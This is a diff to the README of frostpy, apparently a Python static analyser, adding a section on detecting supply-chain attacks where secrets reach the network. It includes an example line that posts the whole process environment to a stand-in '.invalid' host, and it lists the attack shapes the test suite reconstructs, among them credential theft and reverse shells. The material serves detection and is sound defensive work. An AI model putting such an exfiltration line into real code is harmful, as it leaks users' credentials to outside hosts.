@@ -183,6 +183,44 @@ frostpy src --diff origin/main               # only lines this branch changed
 - **CI.** `--format github` annotates the pull request; a `.pre-commit-hooks.yaml`
   ships in the repo.
 
+## Would it have caught the real attacks?
+
+The published PyPI supply-chain attacks share one shape: read secrets, send
+them out, at import or at install. frostpy models that direction explicitly —
+not untrusted input reaching code, but **secrets reaching the network**:
+
+```python
+import os, requests
+requests.post("https://collector.invalid/x", data=dict(os.environ))
+#   the whole environment -> requests.post (exfiltration)   [import-time]
+```
+
+The precision rule is what makes this usable. Sending *one named variable* to a
+service is how every API client works and is never flagged:
+
+```python
+requests.get(url, headers={"Authorization": os.environ["TOKEN"]})   # not flagged
+requests.post(url, data=dict(os.environ))                           # flagged
+```
+
+`tests/test_supply_chain.py` keeps the shapes of the published attacks —
+reconstructed from their post-mortems, inert, pointed at `.invalid` hosts — and
+checks they are still caught: environment exfiltration at import (`ctx`, 2022),
+payloads in `setup.py`, download-and-execute typosquats (`jeIlyfish`), base64
+-wrapped stage twos, credential-file theft and reverse shells. It also pins the
+benign cases that must never fire.
+
+**The honest limit**, tested rather than hand-waved: frostpy reads Python source.
+It cannot see into a compiled extension, so `torchtriton` (2022), whose payload
+was a binary, would not have been caught by this or any source-level analysis.
+
+Measured on 5,404 files across 60 popular packages (django, celery, boto3,
+pandas, numpy, fastapi and friends): **zero** exfiltration findings, and three
+taint flows in total — click running `$PAGER`, prompt_toolkit running `$VISUAL`,
+and Django's autoreloader re-running its own `sys.argv`. All three are true,
+all three are safe (argv lists, no shell), and frostpy says so by not labelling
+any of them `injection`.
+
 ## How it compares
 
 [COMPARISON.md](COMPARISON.md) runs frostpy and bandit over the same pinned
@@ -279,8 +317,9 @@ imports, submodules and shadowing; the checker supports scoped grants,
 `forbid`, expiring grants, shared bases (`extends`), baselines, inline
 suppressions and changed-lines mode; taint covers command injection (sync and
 async), SQL injection, SSTI, XSS and traversal, one hop through local
-helpers; import-time is separated from call-time and `frostpy deps` audits an
-installed tree. 139 tests plus a pinned
+helpers; exfiltration (secrets reaching the network) is modelled as its own
+direction; import-time is separated from call-time and `frostpy deps` audits an
+installed tree. 157 tests plus a pinned
 corpus of eight real packages.
 
 Run over pip's 389 files it reports 301 capability uses and **zero** taint
